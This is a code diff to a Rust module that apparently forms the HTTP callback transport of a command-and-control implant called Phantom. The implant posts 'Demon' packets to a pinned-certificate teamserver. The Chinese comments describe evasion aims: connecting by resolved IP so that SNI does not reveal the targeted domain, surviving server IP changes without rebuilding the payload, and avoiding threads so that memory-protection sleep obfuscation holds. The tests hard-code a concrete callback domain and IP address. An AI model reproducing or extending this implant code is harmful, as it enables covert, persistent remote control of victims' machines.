@@ -1,9 +1,29 @@
 //! HTTP transport for Phantom callback traffic.
+//!
+//! 回调地址写域名时，载荷启动后先解析域名，再用解析出的 IP 字面量建立 TLS 连接。
+//! rustls 对 IP 字面量不发送 SNI 扩展，链路上看不到被针对的域名；每次重连都会
+//! 重新解析（带短缓存），因此 VPS 换 IP 后无需重新生成载荷。
+
+use std::net::{IpAddr, SocketAddr, ToSocketAddrs};
+use std::sync::{Arc, Mutex};
+use std::time::{Duration, Instant};
 
 use tracing::{debug, warn};
 
 use crate::config::PhantomConfig;
 use crate::error::PhantomError;
+
+/// DNS 解析结果的缓存时长。
+///
+/// 太短会让每个心跳都多一次 DNS 查询；太长会让换 IP 后的恢复变慢。
+/// 连接失败时缓存会立即失效，所以 5 分钟只是“没有失败时”的上限。
+const RESOLUTION_CACHE_TTL: Duration = Duration::from_secs(300);
+
+/// URL 未显式写端口时的 HTTPS 默认端口。
+const DEFAULT_HTTPS_PORT: u16 = 443;
+
+/// URL 未显式写端口时的 HTTP 默认端口。
+const DEFAULT_HTTP_PORT: u16 = 80;
 
 /// Returns true if `error` is a pre-connect failure — the packet never left the client.
 ///
@@ -37,11 +57,144 @@ fn is_pre_connect_failure(error: &reqwest::Error) -> bool {
     error.to_string().contains("Connection refused")
 }
 
+/// 同步 DNS 解析器：所有查询都在调用线程上完成。
+///
+/// reqwest 默认的 `GaiResolver` 会把域名查询丢进 `tokio::task::spawn_blocking`，
+/// 留下一个名为 `tokio-rt-worker` 的阻塞池线程。Phantom 的 mprotect 睡眠要求
+/// 保护窗口内进程只有一个线程，否则该线程访问 `[heap]` 会直接 SIGSEGV
+/// （VPS 实测：`Thread 2 "tokio-rt-worker" received signal SIGSEGV`）。
+/// 这里直接调用 `getaddrinfo`，不创建任何常驻线程。
+#[derive(Debug, Clone, Copy, Default)]
+struct SyncDnsResolver;
+
+impl reqwest::dns::Resolve for SyncDnsResolver {
+    fn resolve(&self, name: reqwest::dns::Name) -> reqwest::dns::Resolving {
+        let host = name.as_str().to_owned();
+        Box::pin(async move {
+            // 端口填 0，真实端口由 hyper 按 URL 补齐。
+            let addrs: Vec<SocketAddr> = (host.as_str(), 0u16)
+                .to_socket_addrs()
+                .map_err(|error| -> Box<dyn std::error::Error + Send + Sync> { Box::new(error) })?
+                .collect();
+            Ok(Box::new(addrs.into_iter()) as Box<dyn Iterator<Item = SocketAddr> + Send>)
+        })
+    }
+}
+
 /// Stateless HTTP transport wrapper.
 #[derive(Debug)]
 pub struct HttpTransport {
+    /// 复用的 reqwest 客户端（不保留空闲连接）。
     client: reqwest::Client,
+    /// 配置里的原始回调 URL。
+    ///
+    /// 域名场景下只用于日志和 DNS 解析；真正发请求的地址由 [`Self::request_target`]
+    /// 按解析结果重建。
     callback_url: String,
+    /// 回调地址的拆分结果。
+    target: CallbackTarget,
+    /// 是否启用“域名先解析、再用 IP 建连”。
+    ///
+    /// 只在 HTTPS + 固定证书时启用：固定证书时信任锚就是载荷内置的那张证书，
+    /// 跳过主机名校验不会降低身份认证强度；系统 CA 场景必须保留严格校验。
+    ip_literal_callback: bool,
+    /// DNS 解析缓存；锁中毒时按“没有缓存”处理。
+    resolved: Mutex<Option<ResolvedAddress>>,
+}
+
+/// 回调地址的拆分结果。
+#[derive(Debug, Clone)]
+struct CallbackTarget {
+    /// 主机名（域名或 IP 字面量）。
+    host: String,
+    /// 目标端口。
+    port: u16,
+    /// 是否使用 TLS。
+    https: bool,
+    /// 路径与查询串，保证以 `/` 开头。
+    path_and_query: String,
+}
+
+/// 一次 DNS 解析的结果。
+#[derive(Debug)]
+struct ResolvedAddress {
+    /// 解析得到的 IP。
+    ip: IpAddr,
+    /// 解析完成时间，用于判断缓存是否过期。
+    resolved_at: Instant,
+}
+
+impl CallbackTarget {
+    /// 从回调 URL 拆出建连所需字段。
+    ///
+    /// 只接受 http/https；其他 scheme 说明配置有问题，直接报错而不是静默回退。
+    fn parse(raw: &str) -> Result<Self, PhantomError> {
+        let url = reqwest::Url::parse(raw)
+            .map_err(|error| PhantomError::Transport(format!("invalid callback url: {error}")))?;
+
+        let https = match url.scheme() {
+            "https" => true,
+            "http" => false,
+            other => {
+                return Err(PhantomError::Transport(format!(
+                    "unsupported callback scheme: {other}"
+                )));
+            }
+        };
+
+        let host = url
+            .host_str()
+            .ok_or_else(|| PhantomError::Transport("callback url has no host".to_owned()))?
+            .to_owned();
+        let port = url.port_or_known_default().unwrap_or(if https {
+            DEFAULT_HTTPS_PORT
+        } else {
+            DEFAULT_HTTP_PORT
+        });
+
+        let mut path_and_query = url.path().to_owned();
+        if path_and_query.is_empty() {
+            path_and_query.push('/');
+        }
+        if let Some(query) = url.query() {
+            path_and_query.push('?');
+            path_and_query.push_str(query);
+        }
+
+        Ok(Self { host, port, https, path_and_query })
+    }
+
+    /// 端口是否是该 scheme 的默认端口。
+    fn uses_default_port(&self) -> bool {
+        if self.https { self.port == DEFAULT_HTTPS_PORT } else { self.port == DEFAULT_HTTP_PORT }
+    }
+
+    /// Host 头里使用的主机名：原域名，非默认端口时带端口。
+    ///
+    /// 连接目标虽然是 IP，但 Host 头仍保留域名，便于服务端按虚拟主机区分。
+    fn host_header(&self) -> String {
+        if self.uses_default_port() {
+            self.host.clone()
+        } else {
+            format!("{}:{}", self.host, self.port)
+        }
+    }
+
+    /// 把解析出的 IP 拼回完整 URL。
+    fn format_ip_url(&self, ip: IpAddr) -> String {
+        // IPv6 字面量放进 URL 必须加方括号，否则冒号会被当成端口分隔符。
+        let host = match ip {
+            IpAddr::V4(v4) => v4.to_string(),
+            IpAddr::V6(v6) => format!("[{v6}]"),
+        };
+        format!(
+            "{}://{}:{}{}",
+            if self.https { "https" } else { "http" },
+            host,
+            self.port,
+            self.path_and_query
+        )
+    }
 }
 
 impl HttpTransport {
@@ -51,36 +204,62 @@ impl HttpTransport {
     /// trusted root so the transport only accepts the pinned teamserver certificate.  When no
     /// pinned cert is configured, the system CA store is used instead.
     pub fn new(config: &PhantomConfig) -> Result<Self, PhantomError> {
+        let target = CallbackTarget::parse(&config.callback_url)?;
+
+        // 只有“域名 + HTTPS + 固定证书”才需要 IP 直连：
+        // - 回调本来就是 IP 时不会发 SNI，无需改写；
+        // - 系统 CA 场景要保留严格主机名校验，不能改成 IP 直连。
+        let host_is_ip = target.host.parse::<IpAddr>().is_ok();
+        let ip_literal_callback = target.https && config.pinned_cert_pem.is_some() && !host_is_ip;
+
         // pool_max_idle_per_host(0): background socket tasks would fault during mprotect_sleep; see sleep_obfuscate.rs.
-        let mut builder =
-            reqwest::Client::builder().user_agent(&config.user_agent).pool_max_idle_per_host(0);
+        let mut builder = reqwest::Client::builder()
+            .user_agent(&config.user_agent)
+            .pool_max_idle_per_host(0)
+            .dns_resolver(Arc::new(SyncDnsResolver));
 
         if let Some(pem) = &config.pinned_cert_pem {
             let cert = reqwest::Certificate::from_pem(pem.as_bytes()).map_err(|error| {
                 PhantomError::Transport(format!("invalid pinned certificate: {error}"))
             })?;
             builder = builder.tls_built_in_root_certs(false).add_root_certificate(cert);
+            if ip_literal_callback {
+                // 用 IP 建连后，证书 SAN 里的域名与连接目标必然不匹配。
+                // 这里放宽的只是主机名匹配；证书本身仍必须是载荷里固定的那张。
+                builder = builder.danger_accept_invalid_hostnames(true);
+            }
         }
 
         let client = builder.build().map_err(|error| PhantomError::Transport(error.to_string()))?;
 
-        Ok(Self { client, callback_url: config.callback_url.clone() })
+        Ok(Self {
+            client,
+            callback_url: config.callback_url.clone(),
+            target,
+            ip_literal_callback,
+            resolved: Mutex::new(None),
+        })
     }
 
     /// POST a raw Demon transport packet and return the response body.
     pub async fn send(&self, packet: &[u8]) -> Result<Vec<u8>, PhantomError> {
-        debug!(url = %self.callback_url, packet_len = packet.len(), "sending phantom packet");
+        let (url, host_header) = self.request_target().await?;
+        debug!(url = %url, packet_len = packet.len(), "sending phantom packet");
 
-        let response =
-            self.client.post(&self.callback_url).body(packet.to_vec()).send().await.map_err(
-                |error| {
-                    if is_pre_connect_failure(&error) {
-                        PhantomError::PreConnectFailure(error.to_string())
-                    } else {
-                        PhantomError::Transport(error.to_string())
-                    }
-                },
-            )?;
+        let mut request = self.client.post(&url).body(packet.to_vec());
+        if let Some(host) = host_header {
+            request = request.header(reqwest::header::HOST, host);
+        }
+
+        let response = request.send().await.map_err(|error| {
+            // 连接失败可能来自缓存的旧 IP；清掉缓存，让下一次心跳重新解析。
+            self.invalidate_resolved();
+            if is_pre_connect_failure(&error) {
+                PhantomError::PreConnectFailure(error.to_string())
+            } else {
+                PhantomError::Transport(error.to_string())
+            }
+        })?;
 
         let status = response.status();
         if !status.is_success() {
@@ -92,13 +271,84 @@ impl HttpTransport {
             response.bytes().await.map_err(|error| PhantomError::Transport(error.to_string()))?;
         Ok(body.to_vec())
     }
+
+    /// 计算本次请求实际使用的 URL 与 Host 头。
+    ///
+    /// 未启用 IP 直连时原样使用配置里的 URL，返回 `None` 表示沿用 reqwest 默认 Host。
+    async fn request_target(&self) -> Result<(String, Option<String>), PhantomError> {
+        if !self.ip_literal_callback {
+            return Ok((self.callback_url.clone(), None));
+        }
+
+        let ip = match self.cached_ip() {
+            Some(ip) => ip,
+            None => {
+                let ip = self.resolve_ip().await?;
+                self.store_ip(ip);
+                ip
+            }
+        };
+
+        Ok((self.target.format_ip_url(ip), Some(self.target.host_header())))
+    }
+
+    /// 解析回调域名，优先 IPv4，纯 IPv6 环境再回退。
+    ///
+    /// 这里故意使用标准库的同步 `ToSocketAddrs`，而不是
+    /// `tokio::net::lookup_host`：后者内部走 `spawn_blocking`，会留下阻塞池
+    /// 线程，在 mprotect 睡眠期间访问堆导致崩溃。同步解析只发生在需要建连时。
+    async fn resolve_ip(&self) -> Result<IpAddr, PhantomError> {
+        let addrs =
+            (self.target.host.as_str(), self.target.port).to_socket_addrs().map_err(|error| {
+                PhantomError::PreConnectFailure(format!("resolve {}: {error}", self.target.host))
+            })?;
+
+        let mut fallback_v6 = None;
+        for addr in addrs {
+            match addr.ip() {
+                IpAddr::V4(_) => return Ok(addr.ip()),
+                IpAddr::V6(v6) => {
+                    if fallback_v6.is_none() {
+                        fallback_v6 = Some(IpAddr::V6(v6));
+                    }
+                }
+            }
+        }
+
+        fallback_v6.ok_or_else(|| {
+            PhantomError::PreConnectFailure(format!("no address for {}", self.target.host))
+        })
+    }
+
+    /// 读取未过期的缓存 IP。
+    fn cached_ip(&self) -> Option<IpAddr> {
+        let cache = self.resolved.lock().ok()?;
+        cache
+            .as_ref()
+            .filter(|entry| entry.resolved_at.elapsed() < RESOLUTION_CACHE_TTL)
+            .map(|entry| entry.ip)
+    }
+
+    /// 写入解析结果。
+    fn store_ip(&self, ip: IpAddr) {
+        if let Ok(mut cache) = self.resolved.lock() {
+            *cache = Some(ResolvedAddress { ip, resolved_at: Instant::now() });
+        }
+    }
+
+    /// 让缓存立即失效；解析失败或连接失败后调用。
+    fn invalidate_resolved(&self) {
+        if let Ok(mut cache) = self.resolved.lock() {
+            *cache = None;
+        }
+    }
 }
 
 #[cfg(test)]
 mod tests {
     use std::error::Error;
     use std::io::{Read, Write};
-    use std::net::TcpListener;
+    use std::net::{IpAddr, Ipv4Addr, Ipv6Addr, TcpListener};
     use std::sync::mpsc;
     use std::thread;
 
@@ -124,6 +374,96 @@ mod tests {
         assert!(HttpTransport::new(&config).is_ok());
     }
 
+    #[test]
+    fn parses_domain_callback_target() {
+        let target = super::CallbackTarget::parse("https://aly.113344.xyz:50003/callback?x=1")
+            .expect("回调地址应能解析");
+        assert_eq!(target.host, "aly.113344.xyz");
+        assert_eq!(target.port, 50003);
+        assert!(target.https);
+        assert_eq!(target.path_and_query, "/callback?x=1");
+    }
+
+    #[test]
+    fn ip_literal_callback_requires_pinned_cert_and_domain() {
+        // 域名 + HTTPS + 固定证书：启用 IP 直连。
+        let pinned_domain = PhantomConfig {
+            callback_url: "https://aly.113344.xyz:50003/".to_owned(),
+            pinned_cert_pem: Some(test_cert_pem()),
+            ..Default::default()
+        };
+        assert!(HttpTransport::new(&pinned_domain).expect("build").ip_literal_callback);
+
+        // 没有固定证书：保留系统 CA 的严格主机名校验，不改写。
+        let unpinned_domain = PhantomConfig {
+            callback_url: "https://aly.113344.xyz:50003/".to_owned(),
+            ..Default::default()
+        };
+        assert!(!HttpTransport::new(&unpinned_domain).expect("build").ip_literal_callback);
+
+        // 本来就是 IP：不会发 SNI，无需改写。
+        let pinned_ip = PhantomConfig {
+            callback_url: "https://47.109.103.59:50003/".to_owned(),
+            pinned_cert_pem: Some(test_cert_pem()),
+            ..Default::default()
+        };
+        assert!(!HttpTransport::new(&pinned_ip).expect("build").ip_literal_callback);
+    }
+
+    #[test]
+    fn formats_ipv4_and_ipv6_callback_urls() {
+        let target = super::CallbackTarget::parse("https://aly.113344.xyz:50003/cb?x=1")
+            .expect("回调地址应能解析");
+        assert_eq!(
+            target.format_ip_url(IpAddr::V4(Ipv4Addr::new(47, 109, 103, 59))),
+            "https://47.109.103.59:50003/cb?x=1"
+        );
+        assert_eq!(
+            target.format_ip_url(IpAddr::V6(Ipv6Addr::LOCALHOST)),
+            "https://[::1]:50003/cb?x=1"
+        );
+    }
+
+    #[test]
+    fn host_header_keeps_domain_and_non_default_port() {
+        let custom_port = super::CallbackTarget::parse("https://aly.113344.xyz:50003/cb")
+            .expect("回调地址应能解析");
+        assert_eq!(custom_port.host_header(), "aly.113344.xyz:50003");
+
+        let default_port =
+            super::CallbackTarget::parse("https://aly.113344.xyz/cb").expect("回调地址应能解析");
+        assert_eq!(default_port.port, 443);
+        assert_eq!(default_port.host_header(), "aly.113344.xyz");
+    }
+
+    #[tokio::test]
+    async fn request_target_rewrites_domain_to_ip_literal() {
+        let config = PhantomConfig {
+            callback_url: "https://localhost:50003/cb?x=1".to_owned(),
+            pinned_cert_pem: Some(test_cert_pem()),
+            ..Default::default()
+        };
+        let transport = HttpTransport::new(&config).expect("build");
+        let (url, host) = transport.request_target().await.expect("request target");
+
+        // 不同系统的 localhost 可能先返回 IPv4 或 IPv6；两种写法都必须正确。
+        assert!(
+            url.starts_with("https://127.0.0.1:50003/cb?x=1")
+                || url.starts_with("https://[::1]:50003/cb?x=1")
+        );
+        // Host 头仍保留原域名与端口。
+        assert_eq!(host.as_deref(), Some("localhost:50003"));
+    }
+
+    #[test]
+    fn resolution_cache_can_be_invalidated() {
+        let transport = HttpTransport::new(&PhantomConfig::default()).expect("build");
+        let ip = IpAddr::V4(Ipv4Addr::LOCALHOST);
+        transport.store_ip(ip);
+        assert_eq!(transport.cached_ip(), Some(ip));
+        transport.invalidate_resolved();
+        assert_eq!(transport.cached_ip(), None);
+    }
     #[test]
     fn transport_rejects_invalid_pinned_cert_pem() {
         // PEM markers are present but the base64 content is malformed.
